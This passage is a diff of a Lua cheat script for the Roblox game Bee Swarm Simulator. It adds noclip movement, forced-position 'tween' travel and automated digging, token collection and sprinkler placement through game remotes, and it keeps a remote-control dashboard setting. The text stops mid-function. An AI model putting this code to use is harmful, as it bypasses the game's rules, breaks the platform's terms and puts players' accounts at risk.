@@ -19,29 +19,16 @@ function NiroTrack.stop()
 	table.clear(NiroTrack.threads)
 	table.clear(NiroTrack.conns)
 end
-local NIRO_AVATAR_URL = "https://niro-x.onrender.com/NIRO-X_Logo.webp"
+
+local NIRO_AVATAR_URL = "https://niro-x.onrender.com/NIRO-X_Logo.png"
+
 local PlaceId = 1537690962
 if game.PlaceId ~= 0 and game.PlaceId ~= PlaceId then
 	warn("[niro-x] Expected Bee Swarm Simulator (1537690962), got PlaceId " .. tostring(game.PlaceId))
 end
 
 local env = (getgenv and getgenv()) or _G
-local Actions = {}
-local refreshSliderStyles, buildMultipart, NIROX_TOGGLE_VALUES, NIROX_TOGGLE_PATHS
-local function niroEngine()
-	local hub = env["__niro-x"]
-	return hub and hub.niroXEngine or nil
-end
-local function antiLagGet(key)
-	local e = niroEngine()
-	if not e or type(e.get) ~= "function" then return nil end
-	return e.get("antilag." .. key)
-end
-local function antiLagSet(key, v)
-	local e = niroEngine()
-	if e and type(e.set) == "function" then pcall(e.set, "antilag." .. key, v) end
-end
-local StatusWidget, FPSWidget, ConsoleWidget
+local StatusWidget, FPSWidget
 if env["__niro-x"] and type(env["__niro-x"].shutdown) == "function" then
 	pcall(env["__niro-x"].shutdown)
 	task.wait(0.1)
@@ -67,23 +54,6 @@ local Services = {
 	Lighting = game:GetService("Lighting"),
 	VirtualUser = game:GetService("VirtualUser"),
 }
-
-local TrackedTweens = {}
-do
-	local RealTweenService = Services.TweenService
-	Services.TweenService = setmetatable({}, {
-		__index = function(_, key)
-			if key == "Create" then
-				return function(_, inst, info, goal)
-					local tween = RealTweenService:Create(inst, info, goal)
-					table.insert(TrackedTweens, tween)
-					return tween
-				end
-			end
-			return RealTweenService[key]
-		end,
-	})
-end
 
 local LocalPlayer = Services.Players.LocalPlayer
 while not LocalPlayer do
@@ -297,7 +267,7 @@ local Themes = {
 	{ name = "Pine", am = "#6dffb0", am2 = "#10b981", vi = "#22d3ee", bg0 = "#0a1f17", c1 = "#12301f", c2 = "#17392a", c3 = "#1d4433", c4 = "#22503c", bd = "#2b6248", pn = "#0c2016", pna = 0.25, ln = "#2b6248", lna = 0.7, tx = "#eafff4", mu = "#8fc7a8", rd = "#ff7a7a", gn = "#6dffb0" },
 }
 
-local LogoNames = { "NIRO-X Monogram" }
+local LogoNames = { "niro-x Star" }
 
 local SliderStyleNames = {
 	"Normal Pill", "Slanted", "Smooth Edged", "Square Edged", "Slanted Stripes",
@@ -367,7 +337,7 @@ local AbilityTokenOrder = {
 }
 
 local DefaultConfig = {
-	running = true,
+	running = false,
 	themeIndex = 10,
 	customAccent = "",
 	logoIndex = 1,
@@ -377,21 +347,20 @@ local DefaultConfig = {
 	menuScale = 100,
 	statusWidget = true,
 	fpsMonitor = true,
-	consoleWidget = true,
 	autoRejoin = false,
-	relaunch = true,
+	relaunch = false,
 	relaunchDelay = 5,
 	selectedField = "Pepper Patch",
 	followBoostedField = false,
 	movementMode = "Walk",
-	autoFarm = true,
-	autoSprinkler = true,
+	autoFarm = false,
+	autoSprinkler = false,
 	sprinklerPosition = "Center",
-	autoDig = true,
+	autoDig = false,
 	rotateFields = false,
 	fieldInterval = 10,
-	farmDigitalSmiley = true,
-	farmDigitalDuped = true,
+	farmDigitalSmiley = false,
+	farmDigitalDuped = false,
 	fastrare = false,
 	raretween = {
 		["Gold Egg"] = true,
@@ -406,26 +375,26 @@ local DefaultConfig = {
 		["Magic Bean"] = true,
 		["Blue Extract"] = true,
 		["Red Extract"] = true,
-		Glue = true,
-		Glitter = true,
-		Oil = true,
-		Enzymes = true,
+		Glue = false,
+		Glitter = false,
+		Oil = false,
+		Enzymes = false,
 		["Caustic Wax"] = true,
 		["Swirled Wax"] = true,
-		Turpentine = true,
+		Turpentine = false,
 	},
-	autoConvert = true,
-	standCrosshair = true,
+	autoConvert = false,
+	standCrosshair = false,
 	standCrosshairAt = 90,
 	farmPreciseCrosshairs = false,
-	ignoreGhostTokens = true,
+	ignoreGhostTokens = false,
 	ignoreTrashTokens = false,
-	farmBubbles = true,
-	farmFuzzBombs = true,
-	faceBubbles = true,
-	farmBlooms = true,
-	farmPetalDrops = true,
-	walkFlames = true,
+	farmBubbles = false,
+	farmFuzzBombs = false,
+	faceBubbles = false,
+	farmBlooms = false,
+	farmPetalDrops = false,
+	walkFlames = false,
 	playPuppyBall = false,
 	useMaterials = false,
 	materials = {
@@ -457,8 +426,8 @@ local DefaultConfig = {
 	balloonConvertMins = 15,
 	honeyMaskBalloon = false,
 	defaultMask = "Diamond Mask",
-	farmUnderBalloons = true,
-	balloonLeaveGoldBubbles = true,
+	farmUnderBalloons = false,
+	balloonLeaveGoldBubbles = false,
 	balloonLeaveNormalBubbles = false,
 	farmUnderCloud = false,
 	walkspeedon = false,
@@ -468,65 +437,65 @@ local DefaultConfig = {
 	tweenSpeed = 8,
 	farmSprouts = false,
 	sproutpriority = {},
-	farmbasic = true,
-	farmrare = true,
-	farmmoon = true,
-	farmepic = true,
-	farmlegendary = true,
-	farmsupreme = true,
-	farmgummy = true,
-	farmfestive = true,
+	farmbasic = false,
+	farmrare = false,
+	farmmoon = false,
+	farmepic = false,
+	farmlegendary = false,
+	farmsupreme = false,
+	farmgummy = false,
+	farmfestive = false,
 	autoPlantSprouts = false,
 	spendMagicBeans = false,
 	plantDayOnly = false,
 	plantNightOnly = false,
-	farmPuffshrooms = true,
+	farmPuffshrooms = false,
 	puffHighPriority = false,
 	puffMinLevel = 1,
 	puffMaxLevel = 15,
 	collectCoconuts = false,
-	farmComboCoconuts = true,
+	farmComboCoconuts = false,
 	cocoWithoutAutofarm = false,
 	maxCombo = 20,
-	onlyExtendCocoBuff = true,
+	onlyExtendCocoBuff = false,
 	extendBelow = 15,
 	ownComboOnly = false,
-	collectShowers = true,
-	tweenToShower = true,
+	collectShowers = false,
+	tweenToShower = false,
 	farmMeteorShowers = false,
-	autoStickBug = true,
+	autoStickBug = false,
 	stickBugMaxLevel = 14,
 	stickBugGumdrops = false,
 	autoAntChallenge = false,
 	antPassPriority = "Only if ready",
-	farmLadybugs = true,
-	farmRhinoBeetles = true,
+	farmLadybugs = false,
+	farmRhinoBeetles = false,
 	farmSpiders = false,
 	farmWerewolf = false,
-	autoDodgeMobs = true,
+	autoDodgeMobs = false,
 	dodgeMobRadius = 18,
 	dangermobs = { "Coconut Crab" },
-	bossTunnelBear = true,
-	bossKingBeetle = true,
+	bossTunnelBear = false,
+	bossKingBeetle = false,
 	bossCommandoChick = false,
 	bossCoconutCrab = false,
 	bossMinHoneyStock = 30,
-	autoAcceptQuests = true,
+	autoAcceptQuests = false,
 	questPriority = "Fastest first",
-	questPolarBear = true,
-	questBlackBear = true,
+	questPolarBear = false,
+	questBlackBear = false,
 	questBrownBear = false,
-	questBuckoBee = true,
-	questRileyBee = true,
+	questBuckoBee = false,
+	questRileyBee = false,
 	questHoneyBee = false,
-	questScienceBear = true,
-	questPandaBear = true,
+	questScienceBear = false,
+	questPandaBear = false,
 	questSpiritBear = false,
 	questDapperBear = false,
-	questUseGumdrops = true,
-	questAutoClaim = true,
-	questAutoAccept = true,
-	questPauseOnBagFull = true,
+	questUseGumdrops = false,
+	questAutoClaim = false,
+	questAutoAccept = false,
+	questPauseOnBagFull = false,
 	questSkipGoo = false,
 	questSkipCombat = false,
 	questFieldLimitSec = 15,
@@ -550,7 +519,7 @@ local DefaultConfig = {
 		ignoresmoking = false,
 		harvestpct = false,
 		harvestat = 100,
-		harvesttime = true,
+		harvesttime = false,
 		timetoharvest = 2,
 		comforting = false,
 		motivating = false,
@@ -568,11 +537,11 @@ local DefaultConfig = {
 		refreshingmin = 16,
 		invigoratingmin = 16,
 	},
-	nectarSatisfying = true,
-	nectarMotivating = true,
+	nectarSatisfying = false,
+	nectarMotivating = false,
 	nectarInvigorating = false,
 	nectarRefreshing = false,
-	nectarComforting = true,
+	nectarComforting = false,
 	nectarPriority = "Comforting",
 	nectarSettings = {
 		Satisfying = { priority = 1, minHours = 12 },
@@ -602,30 +571,30 @@ local DefaultConfig = {
 	windRequireBooster = false,
 	hatchEventBees = false,
 	selectedHiveSlots = {},
-	autoClaimHive = true,
+	autoClaimHive = false,
 	hiveSlot = "Any",
 	autoHatchEggs = false,
 	eggType = "Gold",
 	eggsPerRun = 10,
 	verboseLogging = false,
 	drawPathOverlay = false,
-	antiAFK = true,
+	antiAFK = false,
 	digitalSmiley = {
-		bearBeeMorph = true,
-		babyLove = true,
+		bearBeeMorph = false,
+		babyLove = false,
 		scorchingAura = false,
 		minScorching = 45,
 		inspire = false,
 		minInspire = 0,
-		focus = true,
+		focus = false,
 		minFocus = 10,
-		redBoost = true,
+		redBoost = false,
 		minRedBoost = 10,
 		blueBoost = false,
 		minBlueBoost = 0,
-		dupedTokens = true,
+		dupedTokens = false,
 		minDuped = 6,
-		marksOnField = true,
+		marksOnField = false,
 		minMarks = 6,
 	},
 	taskPriorities = Utils.copy(TaskPriorityDefault),
@@ -635,14 +604,14 @@ local DefaultConfig = {
 	webhookUrl = "",
 	webhookIntervalMin = 15,
 	graphIntervalMin = 60,
-	whShowHoney = true,
-	whShowUptime = true,
-	whShowItems = true,
-	whShowBalloon = true,
-	whShowNectars = true,
-	whShowPlanters = true,
+	whShowHoney = false,
+	whShowUptime = false,
+	whShowItems = false,
+	whShowBalloon = false,
+	whShowNectars = false,
+	whShowPlanters = false,
 	whShowConsole = false,
-	whShowGraphs = true,
+	whShowGraphs = false,
 	dashboardKey = "",
 	remoteControl = true,
 	dashboardUrl = "https://niro-x.onrender.com",
@@ -852,14 +821,6 @@ function Stats.resetSession()
 	Stats.lastHoney = h
 	Stats.sessionHoney = 0
 	Stats.honeyPerHour = 0
-	Stats.invStart = nil
-	local okInv, invNow = pcall(Actions.itemCounts)
-	if okInv and type(invNow) == "table" then
-		Stats.invStart = {}
-		for name, count in pairs(invNow) do
-			Stats.invStart[name] = tonumber(count) or 0
-		end
-	end
 end
 
 function Stats.resetFPS()
@@ -1069,7 +1030,483 @@ function Game.activeFieldName()
 	return list[idx]
 end
 
+local Mover = {}
 
+function Mover.cancel()
+	Runtime.moveSerial = (Runtime.moveSerial or 0) + 1
+	if Runtime.noclipConn then
+		pcall(function()
+			Runtime.noclipConn:Disconnect()
+		end)
+		Runtime.noclipConn = nil
+	end
+	if Runtime.activeTween then
+		pcall(function()
+			Runtime.activeTween:Cancel()
+		end)
+		Runtime.activeTween = nil
+	end
+	if Runtime.moveObjects then
+		for _, obj in ipairs(Runtime.moveObjects) do
+			pcall(function()
+				obj:Destroy()
+			end)
+		end
+		Runtime.moveObjects = nil
+	end
+	if Runtime.moveCollision then
+		for part, orig in pairs(Runtime.moveCollision) do
+			if part and part.Parent then
+				pcall(function()
+					part.CanCollide = orig
+				end)
+			end
+		end
+		Runtime.moveCollision = nil
+	end
+	if Runtime.flightHumanoid then
+		local fh = Runtime.flightHumanoid
+		Runtime.flightHumanoid = nil
+		pcall(function()
+			if fh.Parent and fh.Health > 0 then
+				fh:ChangeState(Enum.HumanoidStateType.GettingUp)
+			end
+		end)
+	end
+end
+
+function Mover.updatePathVisual(fromPos, toPos)
+	if not Config.drawPathOverlay then
+		if Runtime.pathPart then
+			pcall(function()
+				Runtime.pathPart:Destroy()
+			end)
+			Runtime.pathPart = nil
+		end
+		return
+	end
+	if not Runtime.pathPart then
+		Runtime.pathPart = Utils.new("Part", {
+			Name = "niro-x_PathLine",
+			Anchored = true,
+			CanCollide = false,
+			Material = Enum.Material.Neon,
+			Color = Utils.hex(Themes[Config.themeIndex].am),
+			Transparency = 0.45,
+			Size = Vector3.new(0.25, 0.25, 1),
+		}, workspace)
+	end
+	local dist = (toPos - fromPos).Magnitude
+	Runtime.pathPart.Size = Vector3.new(0.25, 0.25, math.max(0.5, dist))
+	Runtime.pathPart.CFrame = CFrame.lookAt((fromPos + toPos) * 0.5, toPos)
+end
+
+function Mover.isValid(gen)
+	return Runtime.alive and Config.running and gen == Runtime.generation
+end
+
+function Mover.flightPath(startPos, targetPos)
+	local cruise = math.max(startPos.Y, targetPos.Y) + 14
+	local danger = {}
+	for _, h in ipairs(Actions.hazards(Actions.dodgeRadius())) do
+		danger[#danger + 1] = h
+	end
+	for k, expires in pairs(Mover.blacklist) do
+		local bp = Mover.blacklistPos[k]
+		if bp and os.time() < expires then
+			danger[#danger + 1] = { position = bp, radius = 14 }
+		end
+	end
+	local function segmentHits(a, b)
+		local ab = Vector3.new(b.X - a.X, 0, b.Z - a.Z)
+		local len = ab.Magnitude
+		for _, h in ipairs(danger) do
+			local hp = Vector3.new(h.position.X, 0, h.position.Z)
+			local ap = Vector3.new(a.X, 0, a.Z)
+			local t = len > 0.01 and math.clamp((hp - ap):Dot(ab) / (len * len), 0, 1) or 0
+			local closest = ap + ab * t
+			if (closest - hp).Magnitude < h.radius then
+				return h
+			end
+		end
+		return nil
+	end
+	local hit = segmentHits(startPos, targetPos)
+	if not hit then
+		return { targetPos }
+	end
+	local flatDir = Vector3.new(targetPos.X - startPos.X, 0, targetPos.Z - startPos.Z)
+	local side = flatDir.Magnitude > 0.01 and flatDir.Unit:Cross(Vector3.yAxis) or Vector3.xAxis
+	local mid = (startPos + targetPos) * 0.5
+	local best, bestClear = nil, -math.huge
+	for _, sign in ipairs({ 1, -1 }) do
+		for _, extra in ipairs({ 0, 12, 24 }) do
+			local detour = Vector3.new(mid.X + side.X * sign * (hit.radius + extra), cruise, mid.Z + side.Z * sign * (hit.radius + extra))
+			local clear = math.huge
+			for _, h in ipairs(danger) do
+				clear = math.min(clear, (Vector3.new(detour.X - h.position.X, 0, detour.Z - h.position.Z)).Magnitude - h.radius)
+			end
+			if clear > bestClear then
+				best, bestClear = detour, clear
+			end
+		end
+	end
+	local up = Vector3.new(startPos.X, cruise, startPos.Z)
+	local over = Vector3.new(targetPos.X, cruise, targetPos.Z)
+	return { up, best, over, targetPos }
+end
+
+function Mover.tweenTo(targetPos, gen, speed, interruptFn)
+	local char, hum, root = Game.character()
+	if not char or not hum or not root then
+		return false
+	end
+	Mover.cancel()
+	local serial = Runtime.moveSerial or 0
+	local startPos = root.Position
+	local dist = (startPos - targetPos).Magnitude
+	if dist < 4 then
+		return true
+	end
+	Mover.updatePathVisual(startPos, targetPos)
+	local overrideSpeed = speed and tonumber(speed) or nil
+	local curSpeed = overrideSpeed or (math.clamp(tonumber(Config.tweenSpeed) or 6, 1, 12) * 10)
+	local colMap = {}
+	for _, part in ipairs(char:GetDescendants()) do
+		if part:IsA("BasePart") and part.Parent then
+			colMap[part] = part.CanCollide
+			part.CanCollide = false
+		end
+	end
+	Runtime.moveCollision = colMap
+	Runtime.flightHumanoid = hum
+	Runtime.noclipConn = NiroTrack.conn(Services.RunService.Stepped:Connect(function()
+		if not Mover.isValid(gen) or Runtime.moveSerial ~= serial or not char.Parent then
+			if Runtime.noclipConn then
+				pcall(function() Runtime.noclipConn:Disconnect() end)
+				Runtime.noclipConn = nil
+			end
+			return
+		end
+		for part in pairs(colMap) do
+			if part and part.Parent then
+				part.CanCollide = false
+			end
+		end
+	end))
+	pcall(function()
+		root.AssemblyLinearVelocity = Vector3.zero
+		root.AssemblyAngularVelocity = Vector3.zero
+		hum:ChangeState(Enum.HumanoidStateType.Physics)
+	end)
+	local attachment = Instance.new("Attachment")
+	attachment.Name = "niro-xMovement"
+	attachment.Parent = root
+	local align = Instance.new("AlignPosition")
+	align.Mode = Enum.PositionAlignmentMode.OneAttachment
+	align.Attachment0 = attachment
+	align.Position = targetPos
+	align.MaxForce = math.huge
+	align.MaxVelocity = curSpeed
+	align.Responsiveness = 20
+	align.Parent = root
+	local orient = Instance.new("AlignOrientation")
+	orient.Mode = Enum.OrientationAlignmentMode.OneAttachment
+	orient.Attachment0 = attachment
+	orient.CFrame = root.CFrame.Rotation
+	orient.MaxTorque = math.huge
+	orient.Responsiveness = 20
+	orient.RigidityEnabled = true
+	orient.Parent = root
+	Runtime.moveObjects = { align, orient, attachment }
+	local maximum = os.clock() + 30
+	local path = Mover.flightPath(startPos, targetPos)
+	for _, wp in ipairs(path) do
+		align.Position = wp
+		local deadline = math.min(maximum, os.clock() + (root.Position - wp).Magnitude / math.max(10, curSpeed) + 3)
+		while Mover.isValid(gen)
+			and Runtime.moveSerial == serial
+			and root.Parent
+			and hum.Health > 0
+			and (root.Position - wp).Magnitude > 2.5
+			and os.clock() < deadline
+			and (not interruptFn or not interruptFn())
+		do
+			local vel = overrideSpeed or (math.clamp(tonumber(Config.tweenSpeed) or 6, 1, 12) * 10)
+			align.MaxVelocity = vel
+			pcall(function()
+				root.AssemblyAngularVelocity = Vector3.zero
+			end)
+			task.wait(0.05)
+		end
+		if not (Mover.isValid(gen) and Runtime.moveSerial == serial and root.Parent and hum.Health > 0) then
+			break
+		end
+	end
+	local arrived = Mover.isValid(gen)
+		and Runtime.moveSerial == serial
+		and root.Parent ~= nil
+		and hum.Health > 0
+		and (root.Position - targetPos).Magnitude <= 6
+		and (not interruptFn or not interruptFn())
+	if Runtime.moveSerial == serial then
+		Mover.cancel()
+	end
+	return arrived
+end
+
+local PathfindingService = game:GetService("PathfindingService")
+
+Mover.blacklist = {}
+Mover.blacklistPos = {}
+Mover.failCounts = {}
+Mover.BLACKLIST_SECONDS = 3600
+Mover.MAX_FAILS = 3
+
+local function areaKey(p)
+	return math.floor(p.X / 12) .. ":" .. math.floor(p.Y / 12) .. ":" .. math.floor(p.Z / 12)
+end
+
+function Mover.isBlacklisted(pos)
+	local k = areaKey(pos)
+	local expires = Mover.blacklist[k]
+	if not expires then
+		return false
+	end
+	if os.time() < expires then
+		return true
+	end
+	Mover.blacklist[k] = nil
+	return false
+end
+
+local function recordFailure(pos, reason)
+	local k = areaKey(pos)
+	local n = (Mover.failCounts[k] or 0) + 1
+	Mover.failCounts[k] = n
+	if n >= Mover.MAX_FAILS then
+		Mover.failCounts[k] = nil
+		Mover.blacklist[k] = os.time() + Mover.BLACKLIST_SECONDS
+		Mover.blacklistPos[k] = pos
+		Logger.warn("[Mover] area blacklisted for 1 hour after " .. Mover.MAX_FAILS .. " failed routes: " .. tostring(reason))
+	else
+		Logger.info("[Mover] route failed (" .. n .. "/" .. Mover.MAX_FAILS .. "): " .. tostring(reason))
+	end
+end
+
+local function recordSuccess(pos)
+	Mover.failCounts[areaKey(pos)] = nil
+end
+
+local function groundedGoal(pos, char)
+	local params = RaycastParams.new()
+	params.FilterType = Enum.RaycastFilterType.Exclude
+	params.FilterDescendantsInstances = { char }
+	local hit = workspace:Raycast(pos + Vector3.new(0, 60, 0), Vector3.new(0, -160, 0), params)
+	if hit and hit.Instance and hit.Instance.CanCollide then
+		return Vector3.new(pos.X, hit.Position.Y + 3, pos.Z)
+	end
+	return pos
+end
+
+local function computeRoute(from, to)
+	local ok, path = pcall(PathfindingService.CreatePath, PathfindingService, {
+		AgentRadius = 2,
+		AgentHeight = 5,
+		AgentCanJump = true,
+		AgentCanClimb = false,
+		WaypointSpacing = 4,
+	})
+	if not ok or not path then
+		return nil, "CreatePath failed"
+	end
+	local computed, err = pcall(path.ComputeAsync, path, from, to)
+	if not computed then
+		return nil, "ComputeAsync error: " .. tostring(err)
+	end
+	if path.Status ~= Enum.PathStatus.Success then
+		return nil, "no route (" .. tostring(path.Status) .. ")"
+	end
+	return path
+end
+
+local function walkWaypoints(path, gen, serial, interruptFn)
+	local waypoints = path:GetWaypoints()
+	for _, wp in ipairs(waypoints) do
+		local target = wp.Position
+		local stuckJumps = 0
+		local t0 = os.clock()
+		local _, hum, root = Game.character()
+		if not hum or not root or hum.Health <= 0 then
+			return false, "dead"
+		end
+		hum:MoveTo(target)
+		if wp.Action == Enum.PathWaypointAction.Jump and target.Y - root.Position.Y > 2.5 then
+			hum.Jump = true
+		end
+		local lastPos, stuckSince = root.Position, os.clock()
+		while true do
+			if not Mover.isValid(gen) or Runtime.moveSerial ~= serial then
+				return false, "cancelled"
+			end
+			if interruptFn and interruptFn() then
+				return false, "interrupted"
+			end
+			local _, h2, r2 = Game.character()
+			if not h2 or not r2 or h2.Health <= 0 then
+				return false, "dead"
+			end
+			local flat = Vector3.new(r2.Position.X - target.X, 0, r2.Position.Z - target.Z).Magnitude
+			if flat < 3 and math.abs(r2.Position.Y - target.Y) < 6 then
+				break
+			end
+			if os.clock() - t0 > 7 then
+				return false, "waypoint timeout"
+			end
+			if (r2.Position - lastPos).Magnitude > 0.4 then
+				lastPos = r2.Position
+				stuckSince = os.clock()
+			elseif os.clock() - stuckSince > 0.9 then
+				stuckJumps = stuckJumps + 1
+				if stuckJumps > 3 then
+					return false, "stuck"
+				end
+				if target.Y - r2.Position.Y > 2.5 then
+					h2.Jump = true
+				end
+				h2:MoveTo(target)
+				stuckSince = os.clock()
+			end
+			task.wait(0.1)
+		end
+	end
+	return true
+end
+
+function Mover.moveTo(targetPos, gen, useTween, interruptFn)
+	if Config.movementMode == "Tween" then
+		useTween = true
+	elseif Config.movementMode == "Walk" then
+		useTween = false
+	end
+	local char, hum, root = Game.character()
+	if not hum or not root or hum.Health <= 0 then
+		return false
+	end
+	local dist = (root.Position - targetPos).Magnitude
+	if dist < 4 then
+		return true
+	end
+	if Mover.isBlacklisted(targetPos) then
+		task.wait(0.25)
+		return false
+	end
+	Mover.cancel()
+	pcall(function()
+		if hum:GetState() == Enum.HumanoidStateType.Physics then
+			hum:ChangeState(Enum.HumanoidStateType.GettingUp)
+		end
+	end)
+	local serial = Runtime.moveSerial or 0
+	if useTween or dist > 60 then
+		return Mover.tweenTo(targetPos, gen, nil, interruptFn)
+	end
+	Mover.updatePathVisual(root.Position, targetPos)
+	local goal = groundedGoal(targetPos, char)
+	local ok, why = false, "no attempt"
+	if math.abs(goal.Y - root.Position.Y) < 6 then
+		local direct = { GetWaypoints = function() return { { Position = goal, Action = Enum.PathWaypointAction.Walk } } end }
+		if walkWaypoints(direct, gen, serial, interruptFn) then
+			return true
+		end
+		if not Mover.isValid(gen) or Runtime.moveSerial ~= serial or (interruptFn and interruptFn()) then
+			return false
+		end
+	end
+	for _ = 1, 2 do
+		local path, perr = computeRoute(root.Position, goal)
+		if not path then
+			why = perr
+		else
+			local walked, wwhy = walkWaypoints(path, gen, serial, interruptFn)
+			if walked then
+				local _, _, now = Game.character()
+				ok = now ~= nil and (now.Position - targetPos).Magnitude <= 6
+				why = ok and "arrived" or "ended short"
+				break
+			end
+			why = wwhy
+			if wwhy == "cancelled" or wwhy == "interrupted" or wwhy == "dead" then
+				break
+			end
+		end
+	end
+	if not ok and (useTween or dist > 90) and Mover.isValid(gen) and Runtime.moveSerial == serial and not Mover.isBlacklisted(targetPos) then
+		ok = Mover.tweenTo(targetPos, gen, nil, interruptFn)
+		why = ok and "tween fallback" or "tween failed"
+	end
+	if Mover.isValid(gen) and why ~= "cancelled" and why ~= "interrupted" and why ~= "dead" then
+		if ok then
+			recordSuccess(targetPos)
+		else
+			recordFailure(targetPos, why)
+		end
+	end
+	return ok
+end
+
+local Actions = {}
+
+function Actions.dig()
+	if not Config.autoDig then
+		return
+	end
+	local now = os.clock()
+	if now - Runtime.lastDig < 0.18 then
+		return
+	end
+	local ch, hum = Game.character()
+	if not ch or not hum then
+		return
+	end
+	Runtime.lastDig = now
+	local didLocal = false
+	if not Runtime.collectorRun and now >= Runtime.collectorRetryAt then
+		local ok, collect = pcall(function()
+			local cols = Services.ReplicatedStorage:FindFirstChild("Collectors")
+			local lc = cols and cols:FindFirstChild("LocalCollect")
+			if lc then
+				return require(lc).Run
+			end
+			return nil
+		end)
+		Runtime.collectorRun = (ok and type(collect) == "function") and collect or nil
+		Runtime.collectorRetryAt = now + 30
+	end
+	if Runtime.collectorRun then
+		didLocal = pcall(Runtime.collectorRun)
+	end
+	local tool = ch:FindFirstChildOfClass("Tool")
+	if not tool then
+		local bp = LocalPlayer:FindFirstChildOfClass("Backpack")
+		tool = bp and bp:FindFirstChildOfClass("Tool")
+		if tool then
+			pcall(hum.EquipTool, hum, tool)
+		end
+	end
+	if tool then
+		if type(tool.Activate) == "function" then
+			pcall(tool.Activate, tool)
+		end
+		local click = tool:FindFirstChild("ClickEvent")
+		if click and click:IsA("RemoteEvent") then
+			pcall(click.FireServer, click)
+		end
+	end
+	if not didLocal then
+		Game.fireRemote("ToolCollect")
+	end
+end
 
 local SPRINKLER_COUNTS = {
 	["Basic Sprinkler"] = 1,
@@ -1079,12 +1516,123 @@ local SPRINKLER_COUNTS = {
 	["The Supreme Saturator"] = 1,
 }
 
+function Actions.sprinklerFromName(name)
+	local key = tostring(name or ""):lower():gsub("[^%a]", "")
+	for _, entry in ipairs({ { "supremesaturator", 1, "Supreme Saturator" }, { "diamonddrencher", 4, "Diamond Drenchers" }, { "goldengusher", 3, "Golden Gushers" }, { "silversoaker", 2, "Silver Soakers" }, { "basicsprinkler", 1, "Basic Sprinkler" } }) do
+		if key:find(entry[1], 1, true) then
+			return entry[2], entry[3]
+		end
+	end
+	return nil
+end
 
+function Actions.getSprinklerCount()
+	local ok, name = pcall(function()
+		return require(Services.ReplicatedStorage.ClientStatCache):Get().EquippedSprinkler
+	end)
+	local count, label = Actions.sprinklerFromName(ok and name or nil)
+	if not count then
+		local okR, stats = pcall(function()
+			return Services.ReplicatedStorage.Events.RetrievePlayerStats:InvokeServer()
+		end)
+		count, label = Actions.sprinklerFromName(okR and type(stats) == "table" and stats.EquippedSprinkler or nil)
+	end
+	if count then
+		Runtime.sprinkler = { count, label }
+		return count, label
+	end
+	if Runtime.sprinkler then
+		return Runtime.sprinkler[1], Runtime.sprinkler[2]
+	end
+	Logger.warn("[Sprinkler] could not read your equipped sprinkler, placing 1")
+	return 1, "Sprinkler"
+end
 
+function Actions.sprinklerSpots(count)
+	local r = 15
+	local spots = {}
+	local n = math.max(1, math.min(count or 1, 4))
+	if n == 1 then
+		return { { 0, 0 } }
+	end
+	local offsetDeg = n == 4 and 45 or 90
+	for i = 0, n - 1 do
+		local a = math.rad(offsetDeg + i * 360 / n)
+		table.insert(spots, { math.cos(a) * r, math.sin(a) * r })
+	end
+	return spots
+end
 
+local function jumpAndBuild(gen)
+	local _, hum, root = Game.character()
+	if not hum or not root then
+		return false
+	end
+	hum:Move(Vector3.zero)
+	task.wait(0.15)
+	local gravity = workspace.Gravity
+	local velocity = hum.UseJumpPower and hum.JumpPower or math.sqrt(2 * gravity * hum.JumpHeight)
+	local apex = velocity / gravity
+	hum.Jump = true
+	local started = os.clock()
+	while os.clock() - started < math.max(apex - 0.08, 0.1) do
+		if not Mover.isValid(gen) then
+			return false
+		end
+		task.wait()
+	end
+	return Game.fireRemote("PlayerActivesCommand", { Name = "Sprinkler Builder" })
+end
 
+function Actions.placeSprinkler(fieldPart, gen)
+	if not Config.autoSprinkler or not fieldPart then
+		return
+	end
+	local now = os.clock()
+	if Runtime.lastSprinklerField == fieldPart.Name and now - Runtime.lastSprinklerAt < 45 then
+		return
+	end
+	Runtime.lastSprinklerField = fieldPart.Name
+	Runtime.lastSprinklerAt = now
+	local count, sprName = Actions.getSprinklerCount()
+	local placed = 0
+	for _, offset in ipairs(Actions.sprinklerSpots(count)) do
+		if not Mover.isValid(gen) then
+			break
+		end
+		local _, _, root = Game.character()
+		if not root then
+			break
+		end
+		local spot = Vector3.new(fieldPart.Position.X + offset[1], root.Position.Y, fieldPart.Position.Z + offset[2])
+		Mover.moveTo(spot, gen, false)
+		task.wait(0.2)
+		_, _, root = Game.character()
+		if root and Game.inField(root.Position, fieldPart) and jumpAndBuild(gen) then
+			placed = placed + 1
+			task.wait(1)
+		end
+	end
+	if placed > 0 then
+		Logger.task("[Sprinkler] Placed " .. placed .. "/" .. count .. " " .. sprName .. " in " .. fieldPart.Name)
+	end
+end
 
+function Actions.lootSkipped(icon)
+	return icon == "1472135114" or icon == "2028574353"
+end
 
+function Actions.tweenLoot(config, icon)
+	if not (config and config.fastrare) or Actions.lootSkipped(icon) then
+		return false
+	end
+	for name, selected in pairs(config.raretween or {}) do
+		if selected and table.find(Actions.SproutLoot[name] or {}, icon) then
+			return true
+		end
+	end
+	return false
+end
 
 function Actions.LootItems()
 	local items = {}
@@ -1107,8 +1655,53 @@ local function tokenHiddenByPerf()
 	return false
 end
 
+local function tokenVisualsStripped()
+	local now = os.clock()
+	local c = Runtime.visStripCache
+	if c and now - c.at < 2 then
+		return c.v
+	end
+	local v = false
+	local cols = workspace:FindFirstChild("Collectibles")
+	if cols then
+		local seen, visible = 0, 0
+		for _, t in ipairs(cols:GetChildren()) do
+			if t:IsA("BasePart") then
+				seen += 1
+				if t.Transparency < 0.9 then
+					visible += 1
+				end
+				if seen >= 12 then
+					break
+				end
+			end
+		end
+		v = seen >= 3 and visible == 0
+	end
+	Runtime.visStripCache = { at = now, v = v }
+	return v
+end
 
+local function tokenUsable(tok, maxTrans)
+	if not tok or not tok.Parent or not tok:IsA("BasePart") then
+		return false
+	end
+	local touchedAt = Runtime.touchedTokens and Runtime.touchedTokens[tok]
+	if touchedAt and os.clock() - touchedAt < 600 then
+		return false
+	end
+	if tokenHiddenByPerf() or tokenVisualsStripped() then
+		return true
+	end
+	if tok.Transparency <= (maxTrans or 0.9) then
+		return true
+	end
+	return tok.Transparency <= 0.92 and Actions.tokenKind(tok) ~= nil
+end
 
+local function tokenMaxTrans()
+	return Config.ignoreGhostTokens and 0.65 or 0.92
+end
 
 local TokenIconIds = {
 	["1629547638"] = "Token Link",
@@ -1203,10 +1796,97 @@ NiroTrack.spawn(function()
 	end
 end)
 
+function Actions.tokenAllowed(tok)
+	if not tok then
+		return false
+	end
+	if Config.ignoreTrashTokens and Actions.isTrashToken(tok) then
+		return false
+	end
+	local kind = Actions.tokenKind(tok)
+	if kind and type(Config.abilityTokens) == "table" and Config.abilityTokens[kind] == false then
